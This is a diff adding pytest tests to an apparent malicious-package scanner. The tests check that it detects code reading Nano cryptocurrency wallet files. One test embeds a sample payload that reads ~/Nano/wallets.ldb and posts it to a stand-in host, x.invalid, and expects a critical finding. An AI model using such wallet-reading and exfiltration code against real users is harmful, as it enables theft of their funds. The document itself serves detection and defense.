@@ -20,6 +20,30 @@ from scripts import scan_packages as sp  # noqa: E402
 
 
 
+def test_crypto_theft_flags_nano_node_wallet_store():
+    # The Nano node keeps its wallets in this LMDB file inside its data folder:
+    # ~/Nano on Linux, ~/Library/Nano on macOS, %LOCALAPPDATA%\\Nano on Windows.
+    for s in (
+        'open(os.path.expanduser("~/Nano/wallets.ldb"), "rb")',
+        "p = Path.home() / 'Library' / 'Nano' / 'wallets.ldb'",
+        'os.path.join(os.environ["LOCALAPPDATA"], "Nano", "wallets.ldb")',
+    ):
+        assert sp.RE_CRYPTO_THEFT.search(s), s
+    for s in ("wallets = load_wallets()", "import nano_banana", "cache.ldb"):
+        assert not sp.RE_CRYPTO_THEFT.search(s), s
+
+
+def test_nano_wallet_store_plus_network_is_critical():
+    payload = (
+        "import os, requests\n"
+        "data = open(os.path.expanduser('~/Nano/wallets.ldb'), 'rb').read()\n"
+        "requests.post('http://x.invalid', data = data)\n"
+    )
+    findings = sp.check_py_file(payload, "pkg/_x.py", "pkg")
+    crypto = [f for f in findings if "cryptocurrency wallets" in f.check]
+    assert crypto and crypto[0].severity == sp.CRITICAL, findings
+
+
 def test_fixture_files_exist():
     for name in ("malicious_wheel.whl", "clean_wheel.whl", "malicious_sdist.tar.gz"):
         assert (FIXTURES / name).is_file(), name
